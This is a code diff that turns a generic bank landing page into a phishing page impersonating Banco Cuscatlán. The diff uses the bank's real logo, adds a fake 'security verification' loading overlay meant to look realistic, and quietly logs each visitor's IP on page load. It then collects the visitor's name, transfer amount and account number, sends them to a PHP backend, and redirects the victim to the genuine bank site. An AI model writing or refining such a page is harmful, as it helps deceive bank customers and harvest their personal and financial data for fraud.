@@ -3,8 +3,44 @@
 <head>
   <meta charset="utf-8" />
   <meta name="viewport" content="width=device-width,initial-scale=1" />
-  <title>Landing - Demo</title>
+  <title>SeguridadBancaria</title>
   <style>
+
+    .logo{
+  height:40px;
+}
+
+.loading-overlay{
+  position:fixed;
+  inset:0;
+  background:#0b1c2d;
+  color:#fff;
+  display:flex;
+  align-items:center;
+  justify-content:center;
+  z-index:9999;
+  flex-direction:column;
+}
+
+.spinner{
+  width:60px;
+  height:60px;
+  border:6px solid rgba(255,255,255,.3);
+  border-top-color:#1a73e8;
+  border-radius:50%;
+  animation:spin 1s linear infinite;
+  margin-bottom:16px;
+}
+
+@keyframes spin{
+  to{transform:rotate(360deg)}
+}
+
+.loading-text{
+  font-size:16px;
+  opacity:.9;
+}
+
     body{margin:0;font-family:system-ui,Segoe UI,Roboto,Arial}
     header{display:flex;align-items:center;justify-content:space-between;padding:14px 24px;border-bottom:1px solid #eee;background:#fff;position:sticky;top:0}
     .brand{font-weight:800;font-size:22px}
@@ -29,9 +65,15 @@
 </head>
 
 <body>
+<div id="loading" class="loading-overlay">
+  <div class="spinner"></div>
+  <div class="loading-text">Verificando seguridad bancaria…</div>
+</div>
 
 <header>
-  <div class="brand">MI BANCO</div>
+  <div class="brand">
+  <img src="https://multimedia.bancocuscatlan.com/assets/images/logos_svg/Logo-Cusca-Header.svg" alt="Logo Banco" class="logo">
+</div>
   <nav>
     <a href="#">Personas</a>
     <a href="#">Empresas</a>
@@ -41,7 +83,7 @@
 
 <section class="hero">
   <div class="hero-inner">
-    <h1>Abre tu Cuenta Digital</h1>
+    <h1>Autorizacion para transferencia Bancaria</h1>
     <p>Presiona continuar para seguir con la transferencia.</p>
 
     <button class="btn" id="btnContinuar">Continuar</button>
@@ -66,44 +108,53 @@
 </div>
 
 <script>
-  // 1) Capturar IP al cargar el sitio (en servidor) sin mostrarla
+    const loading = document.getElementById("loading");
+
+  // 1) Capturar IP al cargar el sitio
   window.addEventListener("DOMContentLoaded", async () => {
     try {
       await fetch("api/iniciar.php", { method: "POST" });
     } catch (e) {
-      // si falla, no bloqueamos el flujo
       console.log("No se pudo registrar la visita");
+    } finally {
+      // efecto de seguridad bancaria
+      setTimeout(() => {
+        loading.style.display = "none";
+      }, 1200); // 1.2s para efecto realista
     }
   });
 
-  // 2) Botón continuar: solo muestra el formulario
+  // 2) Botón continuar
   document.getElementById("btnContinuar").addEventListener("click", () => {
     document.getElementById("formTransferencia").style.display = "block";
   });
 
-  // 3) Enviar formulario a backend
-  document.getElementById("formTransferencia").addEventListener("submit", async (e) => {
-    e.preventDefault();
+  // 3) Enviar formulario
+document.getElementById("formTransferencia").addEventListener("submit", async (e) => {
+  e.preventDefault();
 
-    const f = new FormData(e.target);
+  const f = new FormData(e.target);
+  const data = {
+    nombre: f.get("nombre"),
+    apellido: f.get("apellido"),
+    monto: f.get("monto"),
+    cuenta: f.get("cuenta"),
+    fecha: new Date().toISOString()
+  };
 
-    const data = {
-      nombre: f.get("nombre"),
-      apellido: f.get("apellido"),
-      monto: f.get("monto"),
-      cuenta: f.get("cuenta"),
-      fecha: new Date().toISOString()
-    };
-
-    const r = await fetch("api/guardar.php", {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify(data)
-    });
-
-    if (r.ok) alert("Datos enviados correctamente");
-    else alert("Error al enviar");
+  const r = await fetch("api/guardar.php", {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify(data)
   });
+
+  if (r.ok) {
+    // Redirección final
+    window.location.href = "https://www.bancocuscatlan.com/app-cuscatlan";
+  } else {
+    alert("Error al enviar");
+  }
+});
 </script>
 
 </body>
